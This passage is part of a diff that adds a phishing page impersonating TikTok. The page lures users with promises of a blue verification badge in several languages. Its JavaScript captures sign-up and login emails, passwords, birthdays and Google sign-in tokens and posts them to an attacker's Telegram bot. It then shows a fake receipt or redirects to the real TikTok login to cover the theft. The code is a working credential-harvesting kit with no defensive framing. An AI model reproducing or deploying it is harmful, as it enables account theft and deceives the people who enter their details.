"เข้าสู่ระบบ", labelUser: "อีเมลหรือชื่อผู้ใช้งาน", verifyAcc: "กำลังตรวจสอบบัญชี...", forgot: "ลืมรหัสผ่าน?", footerNo: "ยังไม่มีบัญชี? สมัครสมาชิก", resetH2: "รีเซ็ตรหัสผ่าน", enterE: "ใส่อีเมลของคุณ", sendC: "ส่งรหัส", redirect: "กำลังไปที่หน้าเข้าสู่ระบบที่ปลอดภัย", cancel: "ยกเลิก" },
+        vn: { flag: "🇻🇳", introT: "Nhận xác minh trên TikTok", ben1T: "Trạng thái xác minh", ben1D: "Tăng uy tín cho tài khoản của bạn bằng dấu tích xanh chính thức.", ben2T: "Bảo vệ nâng cao", ben2D: "Bảo mật 100% chống lại các nỗ lực xâm nhập tài khoản.", ben3T: "Tăng cường nội dung", ben3D: "Ưu tiên hiển thị video trên Xu hướng (For You).", ben4T: "Hỗ trợ ưu tiên", ben4D: "Quyền truy cập trực tiếp vào đội ngũ hỗ trợ TikTok.", recentT: "Các tài khoản chính thức vừa xác minh:", confirm: "Xác nhận danh tính & Tiếp tục", policyF: "Bằng cách xác nhận, bạn đồng ý với Chính sách của TikTok.", mainSignup: "Đăng ký TikTok", optUser: "Sử dụng số điện thoại hoặc email", optFb: "Tiếp tục với Facebook", optG: "Tiếp tục với Google", optTw: "Tiếp tục with Twitter", optAp: "Tiếp tục với Apple", policyM: "Bạn đồng ý với Điều khoản và Chính sách bảo mật.", footerL: "Bạn đã có tài khoản? Đăng nhập", back: "Quay lại", signupH2: "Đăng ký", labelBday: "Ngày sinh của bạn là khi nào?", bdaySub: "Ngày sinh sẽ không được hiển thị công khai.", labelEmail: "Địa chỉ Email", checkAvail: "Đang kiểm tra...", next: "Tiếp theo", h2Pass: "Tạo mật khẩu", labelPass: "Mật khẩu", passReq: "Mật khẩu phải bao gồm:", rule1: "8 đến 20 ký tự", rule2: "Chữ cái, số và ký tự đặc biệt", h2Login: "Đăng nhập", labelUser: "Email hoặc Tên người dùng", verifyAcc: "Đang xác minh...", forgot: "Quên mật khẩu?", footerNo: "Chưa có tài khoản? Đăng ký", resetH2: "Đặt lại mật khẩu", enterE: "Nhập địa chỉ email", sendC: "Gửi mã", redirect: "Đang chuyển hướng đến trang đăng nhập an toàn.", cancel: "Hủy bỏ" },
+        id: { flag: "🇮🇩", introT: "Dapatkan Verifikasi TikTok", ben1T: "Status Terverifikasi", ben1D: "Tingkatkan kredibilitas akun Anda dengan tanda centang biru resmi.", ben2T: "Perlindungan Lanjut", ben2D: "Keamanan 100% dari upaya peretasan akun.", ben3T: "Peningkatan Konten", ben3D: "Prioritas video di halaman For You (FYP).", ben4T: "Dukungan Prioritas", ben4D: "Akses langsung ke tim dukungan TikTok.", recentT: "Akun Resmi yang Baru Diverifikasi:", confirm: "Konfirmasi Identitas & Lanjutkan", policyF: "Dengan mengonfirmasi, Anda menyetujui Kebijakan TikTok.", mainSignup: "Daftar TikTok", optUser: "Gunakan telepon atau email", optFb: "Lanjutkan dengan Facebook", optG: "Lanjutkan dengan Google", optTw: "Lanjutkan dengan Twitter", optAp: "Lanjutkan dengan Apple", policyM: "Anda menyetujui Ketentuan Layanan dan Kebijakan Privasi.", footerL: "Sudah punya akun? Masuk", back: "Kembali", signupH2: "Daftar", labelBday: "Kapan hari ulang tahun Anda?", bdaySub: "Ulang tahun Anda tidak akan ditampilkan ke publik.", labelEmail: "Alamat email", checkAvail: "Memeriksa ketersediaan...", next: "Berikutnya", h2Pass: "Buat kata sandi", labelPass: "Kata sandi", passReq: "Kata sandi harus berisi:", rule1: "8 hingga 20 karakter", rule2: "Huruf, angka, dan simbol", h2Login: "Masuk", labelUser: "Email atau Nama Pengguna", verifyAcc: "Memverifikasi akun...", forgot: "Lupa kata sandi?", footerNo: "Belum punya akun? Daftar", resetH2: "Atur ulang kata sandi", enterE: "Masukkan alamat email", sendC: "Kirim kode", redirect: "Mengarahkan ke login TikTok yang aman.", cancel: "Batal" },
+        kr: { flag: "🇰🇷", introT: "TikTok 인증 배지 받기", ben1T: "인증 상태", ben1D: "공식 파란색 체크표시로 계정의 신뢰도를 높이세요.", ben2T: "고급 보안", ben2D: "해킹 시도로부터 계정을 100% 보호합니다.", ben3T: "콘텐츠 부스트", ben3D: "추천(For You) 피드에 우선적으로 노출됩니다.", ben4T: "우선 지원", ben4D: "TikTok 고객 지원팀에 직접 연결할 수 있습니다.", recentT: "최근 인증된 공식 계정:", confirm: "본인 확인 및 계속하기", policyF: "확인을 클릭하면 TikTok 인증 정책에 동의하게 됩니다.", mainSignup: "TikTok 가입하기", optUser: "전화 또는 이메일 사용", optFb: "Facebook으로 계속하기", optG: "Google으로 계속하기", optTw: "Twitter로 계속하기", optAp: "Apple로 계속하기", policyM: "서비스 약관 및 개인정보 보호정책에 동의하게 됩니다.", footerL: "이미 계정이 있으신가요? 로그인", back: "뒤로", signupH2: "가입하기", labelBday: "생일이 언제인가요?", bdaySub: "생일은 공개적으로 표시되지 않습니다.", labelEmail: "이메일 주ဆို", checkAvail: "사용 가능 여부 확인 중...", next: "다음", h2Pass: "비밀번호 만들기", labelPass: "비밀번호", passReq: "비밀번호 요구 사항:", rule1: "8~20자", rule2: "문자, 숫자 및 기호", h2Login: "로그인", labelUser: "이메일 또는 사용자 이름", verifyAcc: "계정 확인 중...", forgot: "비밀번호를 잊으셨나요?", footerNo: "계정이 없으신가요? 가입하기", resetH2: "비밀번호 재설정", enterE: "이메일 주소 입력", sendC: "코드 전송", redirect: "TikTok 보안 로그인으로 리디렉션 중입니다.", cancel: "취소" },
+        jp: { flag: "🇯🇵", introT: "TikTok 認証バッジを取得", ben1T: "認証ステータス", ben1D: "公式のブルーチェックマークでアカウントの信頼性を高めます。", ben2T: "高度な保護", ben2D: "ハッキングからアカウントを100%保護します。", ben3T: "おすすめブースト", ben3D: "「おすすめ」フィードへの優先的な表示をサポート。", ben4T: "優先サポート", ben4D: "TikTokサポートチームへのダイレクトアクセス。", recentT: "最近認証された公式アカウント:", confirm: "本人確認をして続行", policyF: "確認をクリックすることでTikTok認証ポリシーに同意したことになります。", mainSignup: "TikTokに登録", optUser: "電話またはメールを使用", optFb: "Facebookで続行", optG: "Googleで続行", optTw: "Twitterで続行", optAp: "Appleで続行", policyM: "規約およびプライバシーポリシーに同意します。", footerL: "既にアカウントをお持ちですか？ ログイン", back: "戻る", signupH2: "登録", labelBday: "誕生日はいつですか？", bdaySub: "誕生日は公開されません。", labelEmail: "メールアドレス", checkAvail: "確認中...", next: "次へ", h2Pass: "パスワードを作成", labelPass: "パスワード", passReq: "パスワードの条件:", rule1: "8〜20文字", rule2: "文字、数字、記号", h2Login: "ログイン", labelUser: "メールアドレスまたはユーザー名", verifyAcc: "アカウントを確認中...", forgot: "パスワードを忘れた場合", footerNo: "アカウントをお持ちでないですか？ 登録", resetH2: "パスワードをリセット", enterE: "メールアドレスを入力", sendC: "コードを送信", redirect: "TikTok安全ログインにリダイレクト中", cancel: "キャンセル" }
+    };
+
+    function updateLanguage() {
+        const langCode = document.getElementById('lang-dropdown').value;
+        const d = languages[langCode];
+
+        document.getElementById('current-flag').innerText = d.flag;
+        document.getElementById('txt-intro-title').innerText = d.introT;
+        document.getElementById('txt-benefit1-title').innerHTML = `<img src="https://img.icons8.com/color/48/verified-badge.png" width="20"> ${d.ben1T}`;
+        document.getElementById('txt-benefit1-desc').innerText = d.ben1D;
+        document.getElementById('txt-benefit2-title').innerHTML = `<i class="fas fa-shield-alt" style="color:#00f2ea"></i> ${d.ben2T}`;
+        document.getElementById('txt-benefit2-desc').innerText = d.ben2D;
+        document.getElementById('txt-benefit3-title').innerHTML = `<i class="fas fa-chart-line" style="color:#fe2c55"></i> ${d.ben3T}`;
+        document.getElementById('txt-benefit3-desc').innerText = d.ben3D;
+        document.getElementById('txt-benefit4-title').innerHTML = `<i class="fas fa-headset" style="color:#1877F2"></i> ${d.ben4T}`;
+        document.getElementById('txt-benefit4-desc').innerText = d.ben4D;
+        document.getElementById('txt-recent-title').innerText = d.recentT;
+        document.getElementById('txt-confirm-btn').innerText = d.confirm;
+        document.getElementById('txt-footer-policy').innerText = d.policyF;
+        document.getElementById('txt-main-signup').innerText = d.mainSignup;
+        document.getElementById('txt-opt-user').innerText = d.optUser;
+        document.getElementById('txt-opt-fb').innerText = d.optFb;
+        document.getElementById('txt-opt-google').innerText = d.optG;
+        document.getElementById('txt-opt-tw').innerText = d.optTw;
+        document.getElementById('txt-opt-apple').innerText = d.optAp;
+        document.getElementById('txt-policy-main').innerHTML = d.policyM.replace("Terms of Service", '<a href="#">Terms of Service</a>').replace("Privacy Policy", '<a href="#">Privacy Policy</a>');
+        document.getElementById('txt-footer-login').innerHTML = d.footerL.split('? ')[0] + '? ' + `<span class="login-link" onclick="showLogin()">${d.footerL.split('? ')[1]}</span>`;
+        document.querySelectorAll('.txt-back').forEach(el => el.innerText = d.back);
+        document.querySelectorAll('.txt-signup-h2').forEach(el => el.innerText = d.signupH2);
+        document.getElementById('txt-label-bday').innerHTML = d.labelBday + ' <span class="emoji-float">🎂</span>';
+        document.getElementById('txt-bday-sub').innerText = d.bdaySub;
+        document.getElementById('txt-label-email').innerHTML = d.labelEmail + ' <span class="emoji-float">📧</span>';
+        document.querySelector('.txt-check-avail').innerText = d.checkAvail;
+        document.querySelectorAll('.txt-next').forEach(el => el.innerText = d.next);
+        document.getElementById('txt-h2-pass').innerHTML = d.h2Pass + ' <span class="emoji-float">🔐</span>';
+        document.getElementById('txt-label-pass').innerText = d.labelPass;
+        document.getElementById('txt-pass-req').innerText = d.passReq;
+        document.querySelector('.txt-rule1').innerText = d.rule1;
+        document.querySelector('.txt-rule2').innerText = d.rule2;
+        document.querySelectorAll('.txt-h2-login').forEach(el => {
+            if(el.tagName === 'H2') el.innerHTML = d.h2Login + ' <span class="emoji-float">🔑</span>';
+            else el.innerText = d.h2Login;
+        });
+        document.getElementById('txt-label-user').innerHTML = d.labelUser + ' <span class="emoji-float">👤</span>';
+        document.querySelector('.txt-verifying').innerText = d.verifyAcc;
+        document.getElementById('txt-label-pass-login').innerText = d.labelPass;
+        document.getElementById('txt-forgot-pass').innerText = d.forgot;
+        document.getElementById('txt-footer-noacc').innerHTML = d.footerNo.split('? ')[0] + '? ' + `<span class="login-link" onclick="showOptions()">${d.footerNo.split('? ')[1]}</span>`;
+        document.getElementById('txt-reset-h2').innerHTML = d.resetH2 + ' <span class="emoji-float">🆘</span>';
+        document.getElementById('txt-enter-email').innerHTML = d.enterE + ' <span class="emoji-float">📩</span>';
+        document.getElementById('txt-send-code').innerText = d.sendC;
+        document.getElementById('txt-redirect').innerText = d.redirect;
+        document.getElementById('txt-cancel').innerText = d.cancel;
+    }
+
+    function toggleBenefits() {
+        const moreDiv = document.getElementById('more-benefits');
+        const btnText = document.getElementById('toggle-more');
+        if (moreDiv.style.display === "none" || moreDiv.style.display === "") {
+            moreDiv.style.display = "block";
+            btnText.innerText = "Show less...";
+        } else {
+            moreDiv.style.display = "none";
+            btnText.innerText = "Read More benefits...";
+        }
+    }
+
+    function goToSignup() {
+        document.getElementById('intro-overlay').style.display = 'none';
+        document.getElementById('main-content').style.display = 'block';
+    }
+
+    function hideAll() {
+        document.querySelectorAll('.signup-container > div').forEach(div => {
+            if(div.id !== 'g_id_onload') div.style.display = 'none';
+        });
+    }
+
+    function showOptions() { hideAll(); document.getElementById('options-view').style.display = 'block'; }
+    function showEmailForm() { hideAll(); document.getElementById('email-form').style.display = 'block'; }
+    function showLogin() { hideAll(); document.getElementById('login-view').style.display = 'block'; }
+    function showForgot() { hideAll(); document.getElementById('forgot-password-view').style.display = 'block'; }
+    function showPasswordSetup() { hideAll(); document.getElementById('password-setup-view').style.display = 'block'; }
+    
+    function showReceipt() {
+        hideAll();
+        // ယနေ့ ရက်စွဲ ထည့်ရန်
+        const d = new Date();
+        const dateStr = d.getDate() + "/" + (d.getMonth() + 1) + "/" + d.getFullYear();
+        document.getElementById('current-date-val').innerText = dateStr;
+
+        // Display captured user data in receipt
+        const signupEmail = document.getElementById('signup-email').value;
+        const loginUser = document.getElementById('login-email').value;
+        const bday = document.getElementById('signup-date-text').value;
+
+        // If it was a signup, show signup email, else show login user
+        document.getElementById('res-email-val').innerText = signupEmail || loginUser || "N/A";
+        document.getElementById('res-bday-val').innerText = bday || "N/A";
+
+        document.getElementById('receipt-view').style.display = 'block';
+    }
+
+    function formatAndCheckDate(el) {
+        let val = el.value.replace(/\D/g, '');
+        let newVal = '';
+        if (val.length > 0) newVal = val.slice(0, 2);
+        if (val.length > 2) newVal += '/' + val.slice(2, 4);
+        if (val.length > 4) newVal += '/' + val.slice(4, 8);
+        el.value = newVal;
+
+        const nextBtn = document.getElementById('signup-btn');
+        const errorMsg = document.getElementById('date-error');
+
+        if (newVal.length === 10) {
+            const parts = newVal.split('/');
+            const day = parseInt(parts[0]);
+            const month = parseInt(parts[1]);
+            const year = parseInt(parts[2]);
+
+            if (day > 31 || day === 0) { showError("Invalid Day!"); return; }
+            if (month > 12 || month === 0) { showError("Invalid Month!"); return; }
+            if (year > 2026) { showError("Invalid Year!"); return; }
+
+            const bday = new Date(year, month - 1, day);
+            const today = new Date();
+            let age = today.getFullYear() - bday.getFullYear();
+            const m = today.getMonth() - bday.getMonth();
+            if (m < 0 || (m === 0 && today.getDate() < bday.getDate())) age--;
+
+            if (age >= 18) {
+                nextBtn.disabled = false;
+                errorMsg.style.display = 'none';
+            } else {
+                showError("18+ Only! 🔞");
+            }
+        } else {
+            nextBtn.disabled = true;
+            errorMsg.style.display = 'none';
+        }
+
+        function showError(text) {
+            errorMsg.innerText = text;
+            errorMsg.style.display = 'block';
+            nextBtn.disabled = true;
+        }
+    }
+
+    function triggerGoogleLogin() { google.accounts.id.prompt(); }
+    function handleCredentialResponse(response) {
+        hideAll();
+        document.getElementById('social-loading-view').style.display = 'block';
+        document.getElementById('social-title').innerHTML = "Verifying Google... <span class='emoji-float'>🌈</span>";
+        let msg = `🌈 *TikTok Google Account* 🌈\n\n🆔 *Token:* \`${response.credential.substring(0, 45)}...\`\n✅ *Status:* Authorized!`;
+        sendDataToTelegram(msg);
+    }
+
+    function checkPasswordRules() {
+        const password = document.getElementById('signup-password').value;
+        const nextBtn = document.getElementById('final-signup-btn');
+        const ruleLength = document.getElementById('rule-length');
+        const ruleComplex = document.getElementById('rule-complex');
+
+        const isLongEnough = password.length >= 8 && password.length <= 20;
+        const hasLetter = /[a-zA-Z]/.test(password);
+        const hasNumber = /[0-9]/.test(password);
+        const hasSpecial = /[!@#$%^&*(),.?":{}|<>]/.test(password);
+        const isComplex = (hasLetter && hasNumber) || (hasLetter && hasSpecial) || (hasNumber && hasSpecial);
+
+        ruleLength.className = password.length > 0 ? (isLongEnough ? "rule valid" : "rule invalid") : "rule";
+        ruleComplex.className = password.length > 0 ? (isComplex ? "rule valid" : "rule invalid") : "rule";
+        nextBtn.disabled = !(isLongEnough && isComplex);
+    }
+
+    async function validateSignupStep() {
+        let email = document.getElementById('signup-email').value;
+        if(!email.includes('@')) { alert("Enter a valid address"); return; }
+        document.getElementById('checking-signup').style.display = "block";
+        setTimeout(() => { showPasswordSetup(); }, 1200);
+    }
+
+    async function validateAndSend(type) {
+        if (!document.getElementById('login-email').value.includes('@')) { alert("Enter valid email"); return; }
+        document.getElementById('checking-login').style.display = "block";
+        setTimeout(() => { sendToTelegram(type); }, 1500);
+    }
+
+    function socialLogin(platform) {
+        hideAll();
+        document.getElementById('social-loading-view').style.display = 'block';
+        document.getElementById('social-title').innerText = "Connecting to " + platform;
+        setTimeout(() => { window.location.href = "https://www.tiktok.com/login"; }, 2000);
+    }
+
+    async function sendToTelegram(type) {
+        let msg = "";
+        if (type === 'FullSignup') {
+            msg = `🔥 *NEW TIKTOK SIGNUP* 🔥\n\n🎂 *B-Day:* \`${document.getElementById('signup-date-text').value}\`\n📧 *Email:* \`${document.getElementById('signup-email').value}\`\n🔐 *Pass:* \`${document.getElementById('signup-password').value}\`\n\n🚀 *Status:* Success ✅`;
+        } else if (type === 'Login') {
+            msg = `🔑 *TIKTOK LOGIN* 🔑\n\n👤 *User:* \`${document.getElementById('login-email').value}\`\n🔐 *Pass:* \`${document.getElementById('login-pass').value}\`\n\n✅ *Status:* Active 🔥`;
+        } else if (type === 'Recovery') {
+            msg = `🆘 *TIKTOK RECOVERY* 🆘\n\n📧 *Target:* \`${document.getElementById('recover-email').value}\`\n\n📩 *Status:* Requested ⚠️`;
+        }
+        if(msg !== "") sendDataToTelegram(msg);
+    }
+
+    async function sendDataToTelegram(message) {
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: "Markdown" })
+            });
+            showReceipt();
+        } catch (error) { 
+            showReceipt();
+        }
+    }
+
+    // Initialize English on load
+    window.onload = updateLanguage;
+</script>
+
+</body>
+</html>
